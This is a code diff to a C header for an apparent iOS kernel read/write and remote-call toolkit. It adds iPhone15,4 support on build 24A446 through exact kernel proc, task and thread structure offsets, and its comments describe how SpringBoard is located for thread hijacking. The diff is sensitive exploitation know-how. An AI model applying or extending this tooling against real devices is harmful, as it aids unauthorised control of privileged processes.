@@ -209,6 +209,7 @@ typedef enum {
     KRWDuoRemoteCallTarget24A94425,
     KRWDuoRemoteCallTarget24A446,
     KRWDuoRemoteCallTarget24A446H18Phone14,
+    KRWDuoRemoteCallTarget24A446H18Phone15,
 } KRWDuoRemoteCallTarget;
 
 static inline int KRWDuoSystemValueEquals(const char *name,
@@ -238,11 +239,47 @@ static inline KRWDuoRemoteCallTarget KRWDuoRemoteCallCurrentTarget(void)
         } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone14,2") &&
                    KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
             target = KRWDuoRemoteCallTarget24A446H18Phone14;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone15,4") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+            target = KRWDuoRemoteCallTarget24A446H18Phone15;
         } else {
             target = KRWDuoRemoteCallTargetUnsupported;
         }
     });
     return target;
+}
+
+static inline int KRWDuoRemoteCallIsH18Phone24A446(void)
+{
+    KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
+    return target == KRWDuoRemoteCallTarget24A446H18Phone14 ||
+           target == KRWDuoRemoteCallTarget24A446H18Phone15;
+}
+
+static inline void KRWDuoRemoteCallApplyH18Phone24A446Offsets(
+    KRWDuoRemoteCallOffsets *offsets)
+{
+    offsets->allproc = 0;
+    offsets->platform_task_policy = 0;
+    offsets->proc_pid_hash_link = 0xa0;
+    offsets->proc_pid = 0x60;
+    offsets->proc_name = 0x55c;
+    /* Exact build offsets for the modern proc layout. */
+    offsets->proc_task = 0x768;
+    offsets->task_itk_space = 0x310;
+    offsets->thread_control_port = 0x448;
+    offsets->thread_t_tro = 0x410;
+    offsets->thread_task_threads = 0x400;
+    offsets->thread_mutex_lck_mtx_data = 0x438;
+    offsets->thread_ctid = 0x4e8;
+    offsets->thread_ipc_active = 0x42b;
+    offsets->thread_ast = 0x42c;
+    offsets->thread_size = 0x5d0;
+    offsets->thread_zone_element_size = 0x7d0;
+    offsets->thread_mach_exc_os_reason = 0x3b0;
+    offsets->thread_mach_exc_type = 0x3b4;
+    offsets->thread_mach_exc_code = 0x3b8;
+    offsets->thread_mach_exc_subcode = 0x3c0;
 }
 
 static inline const KRWDuoRemoteCallOffsets *
@@ -263,18 +300,21 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
         });
         return &offsets;
     }
-    if (target == KRWDuoRemoteCallTarget24A446H18Phone14) {
+    if (target == KRWDuoRemoteCallTarget24A446H18Phone14 ||
+        target == KRWDuoRemoteCallTarget24A446H18Phone15) {
         static dispatch_once_t once;
         static KRWDuoRemoteCallOffsets offsets;
         dispatch_once(&once, ^{
             offsets = kKRWDuoRemoteCallOffsets24A94425;
-            /* iPhone14,2 / 24A446 (A15, T8110).  Every value below was
-             * checked in the exact kernelcache.release.iphone14 image
-             * extracted from iPhone14,2_27.0.1_24A446_Restore.ipsw
-             * (decoded SHA-256 d99b7719...):
+            /* iPhone14,2 and iPhone15,4 / 24A446 (A15/T8110 and A16/H15)
+             * share the old 0xfffffff... kernel layout and the modern proc
+             * layout.  Every field below was instruction-checked in both
+             * exact 24A446 kernels (iPhone14,2 decoded SHA-256
+             * d99b7719...; iPhone15,4 decoded SHA-256 b508b34e...):
              *   pid_hash_descriptor: proc_find hashes p_pid at +0x60 with
-             *     0x7feb352d/0x846ca68b and loads the descriptor at
-             *     0xfffffff00adb41f8;
+             *     0x7feb352d/0x846ca68b.  The descriptor is loaded at
+             *     0xfffffff00adb41f8 on iPhone14,2 and
+             *     0xfffffff00af97108 on iPhone15,4;
              *   task_threads 0x400 / t_tro 0x410: thread_create stores the
              *     thread_ro pointer at +0x410 and links task+0x50 with
              *     thread+0x400/+0x408;
@@ -287,31 +327,16 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
              *     stores in the guard AST path.
              * p_comm is at +0x55c and the 32-byte p_name at +0x56d; use
              * p_comm (always populated, 17 bytes) rather than p_name.
-             * allproc: no direct allproc consumer was found in this cache;
-             * keep it zero and use the verified PID hash path.  The
-             * by-name fallback therefore requires --rc-target-pid. */
-            offsets.allproc = 0;
-            offsets.pid_hash_descriptor = UINT64_C(0xfffffff00adb41f8);
-            offsets.platform_task_policy = 0;
-            offsets.proc_pid_hash_link = 0xa0;
-            offsets.proc_pid = 0x60;
-            offsets.proc_name = 0x55c;
-            /* Exact build offsets for the modern proc layout. */
-            offsets.proc_task = 0x768;
-            offsets.task_itk_space = 0x310;
-            offsets.thread_control_port = 0x448;
-            offsets.thread_t_tro = 0x410;
-            offsets.thread_task_threads = 0x400;
-            offsets.thread_mutex_lck_mtx_data = 0x438;
-            offsets.thread_ctid = 0x4e8;
-            offsets.thread_ipc_active = 0x42b;
-            offsets.thread_ast = 0x42c;
-            offsets.thread_size = 0x5d0;
-            offsets.thread_zone_element_size = 0x7d0;
-            offsets.thread_mach_exc_os_reason = 0x3b0;
-            offsets.thread_mach_exc_type = 0x3b4;
-            offsets.thread_mach_exc_code = 0x3b8;
-            offsets.thread_mach_exc_subcode = 0x3c0;
+             * allproc: no direct allproc consumer was found in these
+             * caches; keep it zero and resolve SpringBoard through
+             * SpringBoardServices, proc_listallpids, and finally a launchd
+             * p_list.le_prev traversal via the verified PID hash path when
+             * no --rc-target-pid argument is provided. */
+            KRWDuoRemoteCallApplyH18Phone24A446Offsets(&offsets);
+            offsets.pid_hash_descriptor =
+                target == KRWDuoRemoteCallTarget24A446H18Phone14
+                    ? UINT64_C(0xfffffff00adb41f8)
+                    : UINT64_C(0xfffffff00af97108);
         });
         return &offsets;
     }
